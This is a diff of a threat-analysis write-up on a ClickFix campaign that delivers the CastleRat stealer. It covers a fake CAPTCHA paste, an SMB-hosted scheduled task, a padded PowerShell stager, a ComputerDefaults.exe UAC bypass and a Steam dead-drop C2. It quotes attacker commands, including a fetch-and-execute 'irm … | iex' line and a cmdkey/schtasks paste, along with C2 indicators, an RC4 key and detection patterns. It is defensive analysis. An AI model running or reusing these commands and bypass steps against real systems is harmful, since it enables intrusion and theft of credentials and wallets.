@@ -13,10 +13,18 @@ tags: [clickfix, rat, castle-rat, delivery-chain, windows, malware]
 
 ## TL;DR
 
-- The implant read its C2 from a Steam profile name. The endpoint in the run differed from the one I saw when I took the screenshot.
-- Fake Cloudflare CAPTCHA paste creates a scheduled task from an XML file on the attacker's SMB share
-- The task runs a PowerShell stager padded with junk code, which drops a .NET loader
-- The loader brings its own Python runtime, bypasses UAC, and runs CastleRat
+- A fake Cloudflare CAPTCHA paste stores guest SMB credentials and creates a scheduled task (`Lowks`) from an XML file on an attacker share.
+- The task runs a junk-padded PowerShell stager that drops a .NET loader (`maestrovsd.exe`), which pulls signed Python runtimes and PyArmor-protected `.pyc` payloads.
+- Execution elevates via `ComputerDefaults.exe` UAC bypass and launches CastleRat, which reads its C2 address from a Steam profile name.
+- The Steam profile rotated between detonation and later inspection, allowing the operator to redirect implants without rebuilding the binary.
+
+```
+CLASS   : ClickFix loader -> RAT / infostealer
+VECTOR  : Fake CAPTCHA paste -> SMB scheduled task XML
+IMPLANT : CastleRat / NightShadeC2 (bundled Python + .NET loader)
+C2      : 45.88.106[.]190:4545 (Steam dead-drop) / 8.3.0[.]253 (backup)
+IMPACT  : Browser, crypto wallet, password manager, VPN, FTP theft + screenshots
+```
 
 ## Attack Chain
 
@@ -32,36 +40,41 @@ CAPTCHA paste → cmd.exe
   → Steam profile → C2 → CastleRat
 ```
 
-## What happened
+## Analysis
 
-The paste was a one-liner that stored guest creds for an attacker SMB share and created a scheduled task, `Lowks`, from `full.xml` on that share. A trailing `REM I am not a robot - Cloudflare ID: …` made it look like CAPTCHA text. Keeping the task on the share lets the operator change what it runs without touching the lure.
+### 1. CAPTCHA paste to SMB scheduled task
 
-The task pulls a PowerShell stager from `yhofgafjle[.]com`. It's mostly hundreds of lines of dead code to dilute AMSI, with one real function that downloads `maestrovsd.exe`, a ~150KB .NET loader. The loader then fetches full signed Python runtimes (3.9 and 3.13) plus `install.pyc` and `melody.pyc` from `162.33.177[.]16` and `adamcold[.]com`, so the process tree shows a trusted `pythonw.exe` running attacker bytecode. The elevated `ComputerDefaults.exe` process fits an `ms-settings` registry hijack. I didn't observe the registry change itself.
+Endpoint telemetry preserved the pasted one-liner in full: `cmdkey` stored guest credentials for `195.10.205[.]171` and `schtasks /create /xml` imported `Lowks` directly from `\\195.10.205[.]171\kxc\full.xml`. A trailing `REM I am not a robot - Cloudflare ID: …` disguised the paste as CAPTCHA verification. Hosting the task XML on SMB lets the operator swap downstream commands without modifying the lure.
 
-## The Steam dead drop
+### 2. Padded PowerShell stager, bundled Python, and UAC bypass
 
-The implant fetches a Steam Community profile and reads the C2 from the profile name in plain text.
+The scheduled task runs `irm yhofgafjle[.]com | iex`. Inspecting the served script showed hundreds of lines of dead variables and no-op functions (randomized per deployment to dilute AMSI) surrounding a single download-and-run function that drops `maestrovsd.exe`, a ~150 KB .NET loader.
+
+`maestrovsd.exe` fetches full signed Python 3.9 and 3.13 runtimes along with `install.pyc` and `melody.pyc` from `162.33.177[.]16` and `adamcold[.]com`. Execution traces show signed `pythonw.exe` running from two random `C:\ProgramData\` folders so attacker bytecode executes inside a trusted binary. `pythonw.exe` then spawned `ComputerDefaults.exe` at High integrity—consistent with an `ms-settings` registry hijack.
+
+### 3. Steam dead drop and stealer payload
+
+The implant fetches a Steam Community profile and reads its C2 directly from the profile name in plain text:
 
 ![Steam profile dead-drop resolver](assets/steam-dead-drop.png)
 
-The run resolved `45.88.106[.]190:4545`, with a backup at `8.3.0[.]253`. When I later took the screenshot, the profile name showed `nicushka[.]com`. A profile edit can redirect the implant without changing the binary. Config extraction also gave an RC4 key that decrypts two more in-memory stages (~5MB and ~15MB). The Python is PyArmor-protected, so static analysis of the `.pyc` files went nowhere.
+```
+Detonation C2 : 45.88.106[.]190:4545  (backup: 8.3.0[.]253)
+Later capture : nicushka[.]com        (Steam profile name updated in place)
+```
 
-Once it's up, it's a full stealer: Chrome, Edge and Firefox data, a long list of crypto wallets and wallet extensions, 1Password and NordPass directories, VPN configs, FTP clients, and screenshots.
+Config extraction also recovered an RC4 key (`Ymbjo9tV4hdp2Lt0`) that decrypts two additional in-memory stages (~5 MB and ~15 MB). Sandbox verdicts and YARA hits on process dumps tag both CastleRat and NightShadeC2. Once active, the implant operates as a full stealer targeting Chrome, Edge, and Firefox data, crypto wallets and extensions, 1Password and NordPass directories, VPN configs, FTP clients, and screenshots.
 
-## How I know
+## Open Questions
 
-- **The task came from the share.** The pasted command survived in endpoint telemetry, with `cmdkey`, `schtasks /XML` and the UNC path in one command line. High. The lure page itself wasn't preserved.
-- **The stager is padding plus one function.** I read the script served from the stager domain: dead variables, no-op functions, and a single real download-and-run function. High. The variable names look randomized per deployment, so don't hunt on them.
-- **Python runs from `ProgramData`.** The execution trace shows signed `pythonw.exe` from two random `C:\ProgramData\` folders (Python 3.9 and 3.13) running `install.pyc` and `melody.pyc`. High.
-- **UAC bypass via `ComputerDefaults.exe`.** `pythonw.exe` spawned `ComputerDefaults.exe` at High integrity, which fits the `ms-settings` handler hijack. High on the process chain. I treated the registry rewrite as part of the technique rather than something I observed on its own.
-- **Family is CastleRat / NightShadeC2.** The sandbox verdict named both, and YARA hits on process dumps tagged both. Those hits suggest related code. Medium: this rests on those hits and infrastructure overlap, not a code comparison.
+- **Lure page & registry write:** The lure webpage was not preserved, and the `ms-settings` registry modification was inferred from the High-integrity `ComputerDefaults.exe` spawn rather than observed directly.
+- **PyArmor `.pyc` internals & family overlap:** Both `.pyc` files are PyArmor-protected, blocking static analysis; the CastleRat / NightShadeC2 attribution rests on sandbox verdicts, YARA hits, and infrastructure overlap rather than a code comparison.
 
 ## Detection
 
-- `cmdkey /add:<ip>` followed by `schtasks /create /xml` from a UNC path, in one command line, is the paste.
-- Signed `pythonw.exe` running `.pyc` files out of a random folder under `C:\ProgramData\`.
-- `ComputerDefaults.exe` started by that `pythonw.exe` at High integrity is the UAC bypass.
-- A write to `...\Classes\ms-settings\Shell\Open\command` followed by `ComputerDefaults.exe` is the generic form of the same bypass.
+- **SMB-backed scheduled task paste:** `cmdkey /add:<ip>` combined with `schtasks /create /xml` pointing at a UNC path in one command line.
+- **Bundled Python in `ProgramData`:** Signed `pythonw.exe` executing `.pyc` files out of random directories under `C:\ProgramData\`.
+- **`ComputerDefaults.exe` UAC bypass:** `pythonw.exe` spawning `ComputerDefaults.exe` at High integrity, or any write to `...\Classes\ms-settings\Shell\Open\command` followed by `ComputerDefaults.exe`.
 
 ## ATT&CK
 
